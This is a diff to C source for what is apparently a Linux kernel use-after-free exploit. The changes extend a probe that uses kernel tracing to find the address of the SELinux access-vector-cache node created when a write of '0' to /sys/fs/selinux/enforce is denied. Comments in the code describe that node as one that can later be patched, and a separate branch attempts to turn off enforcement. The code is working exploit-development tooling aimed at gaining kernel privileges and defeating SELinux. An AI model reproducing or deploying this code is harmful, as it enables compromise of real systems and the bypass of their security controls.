@@ -760,9 +760,14 @@ static unsigned long long trace_cred_ptr(const unsigned char *b, size_t n,
  * avc_node whose avd.allowed can then be patched. */
 #define AVC_SITE_LOW21 0xef924UL  /* 5.4 return PC after avc_alloc_node's kmem_cache_alloc */
 
+static int g_avc_hit_count;
+static unsigned long long g_avc_hit_ptrs[8];
+
 static unsigned long long trace_avc_ptr(const unsigned char *b, size_t n,
                                         int pid) {
     unsigned long long last = 0;
+    g_avc_hit_count = 0;
+    memset(g_avc_hit_ptrs, 0, sizeof(g_avc_hit_ptrs));
     for (size_t base = 0; base + TR_PAGE <= n; base += TR_PAGE) {
         unsigned long long commit = trace_u64(b, base + 8);
         size_t o = base + 16, end = base + 16 + commit;
@@ -798,8 +803,12 @@ static unsigned long long trace_avc_ptr(const unsigned char *b, size_t n,
                 }
                 site = trace_u64(b, p + 8);
                 ptr = trace_u64(b, p + 16);
-                if ((site & 0x1fffff) == AVC_SITE_LOW21)
+                if ((site & 0x1fffff) == AVC_SITE_LOW21) {
                     last = ptr;
+                    if (g_avc_hit_count < 8)
+                        g_avc_hit_ptrs[g_avc_hit_count] = ptr;
+                    g_avc_hit_count++;
+                }
             }
             if (total < 4)
                 break;
@@ -997,6 +1006,10 @@ struct avc_probe_result {
     int32_t  open_ok, open_err, write_err;
     int32_t  enforce_before, enforce_after, fsuid;
     int32_t  restore_attempted, restore_ret, restore_err;
+    int32_t  hits_first, hits_second;
+    int32_t  write2_ret, write2_err;
+    uint64_t node_second;
+    uint64_t candidates[8];
 };
 
 struct avc_grant_result {
@@ -1312,7 +1325,13 @@ static int wait_child_main(void) {
             /* Non-patching AVC observation: the only deny-trigger is writing
              * "0" while currently enforcing. If that unexpectedly succeeds,
              * immediately write "1" back (the process that just passed the
-             * check can also restore it). No avc_node bytes are modified. */
+             * check can also restore it). No avc_node bytes are modified.
+             *
+             * Improved identification: open the file BEFORE arming the trace,
+             * so only allocations made inside the write(2) call are collected.
+             * Enumerate every avc_alloc_node return for this pid. If denied,
+             * repeat the denied write under a fresh trace: a cached decision
+             * should return without allocating another node. */
             struct avc_probe_result ar;
             unsigned char *tb = malloc(TRACE_BUF_BYTES);
             memset(&ar, 0, sizeof(ar));
@@ -1321,19 +1340,28 @@ static int wait_child_main(void) {
             int acpu = sched_getcpu();
             if (acpu < 0)
                 acpu = 0;
-            trace_reset();
-            trace_wr(TR_PATH "/tracing_on", "1");
             int af = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
             if (af < 0) {
                 ar.open_err = errno;
             } else {
                 ar.open_ok = 1;
+                trace_reset();
+                trace_wr(TR_PATH "/tracing_on", "1");
                 errno = 0;
                 ssize_t aw = write(af, "0", 1);
                 ar.write_ret = (int64_t)aw;
                 if (aw < 0)
                     ar.write_err = errno;
-                close(af);
+                trace_wr(TR_PATH "/tracing_on", "0");
+                if (tb) {
+                    long tn = trace_read_cpu(acpu, tb, TRACE_BUF_BYTES);
+                    if (tn > 0) {
+                        ar.node = trace_avc_ptr(tb, (size_t)tn, (int)getpid());
+                        ar.hits_first = g_avc_hit_count;
+                        for (int q = 0; q < g_avc_hit_count && q < 8; q++)
+                            ar.candidates[q] = g_avc_hit_ptrs[q];
+                    }
+                }
                 if (aw == 1) {
                     ar.restore_attempted = 1;
                     int rf = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
@@ -1348,21 +1376,56 @@ static int wait_child_main(void) {
                             ar.restore_err = errno;
                         close(rf);
                     }
+                } else {
+                    /* Second denied attempt, traced separately, to see if the
+                     * decision is cached (expect zero new avc_node allocs). */
+                    lseek(af, 0, SEEK_SET);
+                    trace_reset();
+                    trace_wr(TR_PATH "/tracing_on", "1");
+                    errno = 0;
+                    ssize_t aw2 = write(af, "0", 1);
+                    ar.write2_ret = (int32_t)aw2;
+                    if (aw2 < 0)
+                        ar.write2_err = errno;
+                    trace_wr(TR_PATH "/tracing_on", "0");
+                    if (tb) {
+                        long tn2 = trace_read_cpu(acpu, tb, TRACE_BUF_BYTES);
+                        if (tn2 > 0) {
+                            ar.node_second = trace_avc_ptr(tb, (size_t)tn2, (int)getpid());
+                            ar.hits_second = g_avc_hit_count;
+                        }
+                    }
+                    if (aw2 == 1) {
+                        ar.restore_attempted = 1;
+                        int rf = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
+                        if (rf < 0) {
+                            ar.restore_err = errno;
+                            ar.restore_ret = -1;
+                        } else {
+                            errno = 0;
+                            ssize_t rw = write(rf, "1", 1);
+                            ar.restore_ret = (int32_t)rw;
+                            if (rw < 0)
+                                ar.restore_err = errno;
+                            close(rf);
+                        }
+                    }
                 }
+                close(af);
             }
-            trace_wr(TR_PATH "/tracing_on", "0");
-            if (tb) {
-                long tn = trace_read_cpu(acpu, tb, TRACE_BUF_BYTES);
-                if (ar.open_ok && tn > 0)
-                    ar.node = trace_avc_ptr(tb, (size_t)tn, (int)getpid());
-                free(tb);
-            }
+            free(tb);
             ar.enforce_after = selinux_enforce_now();
             printf("[child] avc-probe open=%d open_err=%d write_ret=%lld write_err=%d fsuid=%d node=%#llx enforce_before=%d restore=%d/%d errno=%d enforce_after=%d\n",
                    ar.open_ok, ar.open_err, (long long)ar.write_ret, ar.write_err,
                    ar.fsuid, (unsigned long long)ar.node, ar.enforce_before,
                    ar.restore_attempted, ar.restore_ret, ar.restore_err,
                    ar.enforce_after);
+            printf("[child] avc-probe write-only trace first_hits=%d second_hits=%d write2_ret=%d write2_err=%d second_node=%#llx\n",
+                   ar.hits_first, ar.hits_second, ar.write2_ret, ar.write2_err,
+                   (unsigned long long)ar.node_second);
+            for (int q = 0; q < ar.hits_first && q < 8; q++)
+                printf("[child] avc-candidate-first[%d]=%#llx\n", q,
+                       (unsigned long long)ar.candidates[q]);
             (void)!write(4, &ar, sizeof(ar));
         } else if (c == 'G') {
             /* After the parent's single AVC flags write: try setenforce 0,
@@ -2067,6 +2130,12 @@ static int single_shot_uaf_test(int cpu, long spray_n, long spread_ms,
                            ar.restore_ret, ar.restore_err);
                     printf("[*] avc-probe: candidate avc_node=%#llx (observed only; NOT patched)\n",
                            (unsigned long long)ar.node);
+                    printf("[*] avc-probe: write-only first trace hits=%d; second denied attempt hits=%d (write2_ret=%d errno=%d second_node=%#llx)\n",
+                           ar.hits_first, ar.hits_second, ar.write2_ret,
+                           ar.write2_err, (unsigned long long)ar.node_second);
+                    for (int q = 0; q < ar.hits_first && q < 8; q++)
+                        printf("[*] avc-probe: first-write candidate[%d]=%#llx\n",
+                               q, (unsigned long long)ar.candidates[q]);
                     if (ar.open_ok && ar.write_ret < 0 && ar.node &&
                         (ar.node >> 48) == 0xffff && ar.enforce_after == 1) {
                         printf("[+] AVC_PROBE_DENIED_NODE_FOUND: would-be setenforce denied with errno=%d; candidate node canonical; no flags changed\n",
